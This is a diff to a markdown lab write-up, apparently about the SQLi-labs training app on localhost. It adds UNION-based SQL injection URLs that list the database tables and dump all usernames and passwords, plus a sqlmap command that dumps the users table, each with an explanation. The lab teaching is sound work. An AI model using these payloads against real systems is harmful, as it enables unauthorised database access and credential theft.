@@ -87,8 +87,38 @@ By using `id=-1` (a non-existent record), the original query returns no results,
 * The `1` is just a placeholder for the first column (which the page doesn't display)
 
 
+## Union that dumps all tables in current database
+
+`http://127.0.0.1:8090/Less-1?id=-1' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables WHERE table_schema=database()--+`
+
+<img width="985" height="361" alt="image" src="https://github.com/user-attachments/assets/72c8b29d-c10b-4a70-b284-9265932e12af" />
+
+Using `id=-1` ensures no real record is returned so only the injected data is displayed, then `UNION SELECT` appends a second query that pulls all table names from `information_schema.tables` (MySQL's built-in metadata database) and concatenates them into one string using `group_concat`, but only for the current database specified by `database()` — effectively dumping a full list of every table in the target database.
+
+## Union that dumps all usernames and passwords
+
+`http://127.0.0.1:8090/Less-1?id=-1' UNION SELECT 1,group_concat(username),group_concat(password) FROM users--+`
+
+<img width="981" height="331" alt="image" src="https://github.com/user-attachments/assets/b1916977-027b-48d9-ba7e-c862b52c58fa" />
+
+Using `id=-1` ensures no real record is returned (so only the injected data displays), then the `UNION SELECT` appends a second query that pulls all usernames and passwords from the `users` table, with `group_concat()` combining all values into a single string so every username and password dumps out in one result.
 
 
+## SQLmap with medium difficulty and intermediate enumeration, dumping the users table
+
+SQLmap is an open-source penetration testing tool that automates the detection and exploitation of SQL injection vulnerabilities. It can automatically identify injection points, fingerprint the database, and extract data without needing to manually craft payloads like we've been doing
+
+```bash
+sqlmap -u "http://127.0.0.1:8090/Less-1?id=1" --level=3 --risk=2 -D security -T users --dump
+```
+
+`--level=3` and `--risk=2` = medium difficulty/intermediate enumeration   
+   * `--level` and `--risk` control how aggressive sqlmap is with its testing — higher levels test more injection points and use more complex/potentially disruptive payloads
+`-D security` = target the security database   
+`-T users --dump` = dump the users table
+
+
+<img width="269" height="257" alt="image" src="https://github.com/user-attachments/assets/ff928179-b0a6-42f5-a3d9-d33a8fe03c92" />
 
 
 
